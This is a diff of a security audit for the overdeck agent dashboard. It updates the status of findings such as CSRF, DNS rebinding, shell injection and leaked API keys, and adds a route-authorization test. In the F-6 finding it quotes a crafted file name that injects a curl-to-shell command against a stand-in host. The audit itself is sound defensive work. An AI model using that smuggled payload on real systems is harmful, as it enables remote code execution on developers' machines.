@@ -58,21 +58,23 @@ verification rather than fixed here.
 
 | ID | Severity | Finding | Status |
 | --- | --- | --- | --- |
-| F-1 | critical | Any web page can call unguarded mutating routes (CSRF) | Fixed, [#5689](https://github.com/eltmon/overdeck/pull/5689) |
+| F-1 | critical | Any web page can call unguarded mutating routes (CSRF) | Fixed, [#5689](https://github.com/eltmon/overdeck/pull/5689) (merged) |
 | F-2 | critical | DNS rebinding reads every GET route | Fixed, [#5691](https://github.com/eltmon/overdeck/pull/5691) (merged) |
-| F-3 | high | Shell injection through `:issueId` in the Command Deck planning routes | Fix PR in review |
-| F-4 | high (operator decision) | Untrusted tracker text reaches agents that approve their own commands | Raised to the operator |
-| F-5 | high | `GET /api/settings` returns API keys and tracker tokens unmasked | Issue to file |
-| F-6 | high | Workspace file names reach a shell in the clean preview | Issue to file |
-| F-7 | medium (operator decision) | Any Docker container on the host is a trusted local caller | Raised to the operator |
-| F-8 | medium | The git and `gh` shims guard where an agent pushes from, not what it does | Issue to file |
-| F-9 | medium | Any agent can type into another agent's Herdr pane | Issue to file |
-| F-10 | medium | Connect: any device on an account can take over another machine's directory entry | Issue to file |
-| F-11 | medium | Account: device-flow consent phishing yields a device token | Issue to file |
-| F-12 | medium | Share and connect: TURN credentials can be minted without limit | Issue to file |
-| F-13 | medium | Electron 40 in the desktop app has unpatched advisories | Issue to file |
-| F-14 | low | Remote-service hardening: revoked sockets live on, inbox replay, smee URL in diagnostics, inbox secret in error logs, inbox rate-limit bypass | Issue to file |
-| F-15 | low | Smaller command-building and path issues (`JSON.stringify` as shell quoting, agent id path join) | Issue to file |
+| F-3 | high | Shell injection through `:issueId` in the Command Deck planning routes | Fixed, [#5694](https://github.com/eltmon/overdeck/pull/5694) (merged) |
+| F-4 | high (operator decision) | Untrusted tracker text reaches agents that approve their own commands | [#5696](https://github.com/eltmon/overdeck/issues/5696), on the operator's needs-you list |
+| F-5 | high | `GET /api/settings` returns API keys and tracker tokens unmasked | [#5695](https://github.com/eltmon/overdeck/issues/5695) (needs the Settings PUT round trip changed first) |
+| F-6 | high | Workspace file names reach a shell in the clean preview | Fixed, [#5703](https://github.com/eltmon/overdeck/pull/5703) (merged) |
+| F-7 | medium (operator decision) | Any Docker container on the host is a trusted local caller | [#5697](https://github.com/eltmon/overdeck/issues/5697), on the operator's needs-you list |
+| F-8 | medium | The git and `gh` shims guard where an agent pushes from, not what it does | [#5698](https://github.com/eltmon/overdeck/issues/5698) |
+| F-9 | medium | Any agent can type into another agent's Herdr pane | [#5699](https://github.com/eltmon/overdeck/issues/5699) |
+| F-10 | medium | Connect: any device on an account can take over another machine's directory entry | [#5700](https://github.com/eltmon/overdeck/issues/5700) |
+| F-11 | medium | Account: device-flow consent phishing yields a device token | [#5701](https://github.com/eltmon/overdeck/issues/5701) |
+| F-12 | medium | Share and connect: TURN credentials can be minted without limit | [#5701](https://github.com/eltmon/overdeck/issues/5701) |
+| F-13 | medium | Electron 40 in the desktop app has unpatched advisories | [#5702](https://github.com/eltmon/overdeck/issues/5702) |
+| F-14 | low | Remote-service hardening: revoked sockets live on, inbox replay, smee URL in diagnostics, inbox secret in error logs, inbox rate-limit bypass | [#5701](https://github.com/eltmon/overdeck/issues/5701) |
+| F-15 | low | Smaller command-building and path issues (`JSON.stringify` as shell quoting, agent id path join) | [#5702](https://github.com/eltmon/overdeck/issues/5702) |
+| F-16 | high | The stub-UI scan runs branch file names through a shell when a review starts (found by the #5703 review) | [#5706](https://github.com/eltmon/overdeck/issues/5706), fix [#5708](https://github.com/eltmon/overdeck/pull/5708) |
+| F-17 | high | `POST /api/settings` key validation logs the API key to `dashboard.log` (found by the #5694 review) | [#5704](https://github.com/eltmon/overdeck/issues/5704) |
 
 ### F-1 (critical): any web page can call unguarded mutating routes
 
@@ -162,7 +164,7 @@ host names, `*.ts.net`, this machine's hostname, a trusted origin's host, or
 ### F-3 (high): shell injection through `:issueId` in the Command Deck planning routes
 
 **Confirmed:** read, plus the old shell form run against a crafted directory.
-**Fix:** PR pending review.
+**Fix:** [#5694](https://github.com/eltmon/overdeck/pull/5694), merged.
 
 `POST /api/command-deck/planning/:issueId/status-review`
 (`src/dashboard/server/routes/command-deck.ts:796` before the fix) builds
@@ -205,13 +207,13 @@ public input.
 
 ### F-5 (high): `GET /api/settings` returns API keys and tracker tokens unmasked
 
-**Confirmed:** reviewer. Before F-2 this was readable by any web page through
+**Confirmed:** read (`src/lib/settings-api.ts:707` returns `config.apiKeys`). Before F-2 this was readable by any web page through
 DNS rebinding; now it needs a local or credentialed caller. The response
 should mask secrets the way the vault does.
 
 ### F-6 (high): workspace file names reach a shell in the clean preview
 
-**Confirmed:** reviewer. `GET /api/workspaces/:issueId/clean/preview` runs
+**Confirmed:** read. **Fix:** [#5703](https://github.com/eltmon/overdeck/pull/5703), merged. `GET /api/workspaces/:issueId/clean/preview` runs
 `git show ${compareRef}:${relativePath}` through `execAsync` with each code
 file name unquoted (`src/dashboard/server/routes/workspaces/stash-clean.ts:329`).
 A file named `a;curl${IFS}evil|sh;b.ts` committed on a contributor's branch
@@ -228,7 +230,7 @@ to the Traefik container is an operator decision.
 
 ### F-8 to F-15
 
-These are summarized in the table and will be filed as `substrate-improvement`
+These are summarized in the table and are filed as `substrate-improvement` and `security`
 issues with their file and line evidence:
 
 - **F-8:** the git guard (`src/lib/launcher-git-guard.ts:548-558`) refuses
@@ -245,6 +247,29 @@ issues with their file and line evidence:
 - **F-13:** Electron 40.10.6 in `apps/desktop`; the fixes need 41.10.6 or later.
 - **F-14:** remote-service hardening items.
 - **F-15:** smaller command-building and path issues.
+
+## Permanent guard
+
+[#5707](https://github.com/eltmon/overdeck/pull/5707) adds
+`src/dashboard/server/__tests__/route-auth-policy.test.ts` and the declaration
+list `src/dashboard/server/route-auth-policy.ts`.
+
+**How it enumerates:** the test records every `HttpRouter.add` made while
+`server.ts` imports the route modules.
+
+**What it requires:**
+- **Gated routes:** every route under `/api/` or `/events/` must be refused by
+  the real gate to a cross-site page, a DNS-rebinding page and a LAN peer with
+  no credential, except the gate's own declared allowlists.
+- **Other routes:** every route outside those prefixes must be declared with
+  its guard and a reason, with no stale entries.
+
+**What its first run found:** `GET /oauth/account/callback`, which the static
+scan in this audit had missed. That route guards itself (loopback peers only,
+then the PKCE sign-in slot).
+
+**One route it cannot see:** `GET /ws/rpc` registers inside `Layer.unwrap`.
+It is declared with `registeredAtLayerBuild`.
 
 ## What was checked and found sound
 
@@ -282,8 +307,9 @@ issues with their file and line evidence:
 
 ### HTTP routes
 
-The table lists every `HttpRouter.add` registration under
-`src/dashboard/server/` (778 routes). The last column is the guard call a
+The table lists every `HttpRouter.add` registration a static scan found under
+`src/dashboard/server/` (778 registrations). The runtime enumeration in the
+permanent guard is authoritative; it also found `GET /oauth/account/callback`. The last column is the guard call a
 static scan found in the handler body. `delegate(request)` means the handler
 passes the request to another function, which may check it. `none` means the
 handler contains no guard call; for a non-GET route that means only the
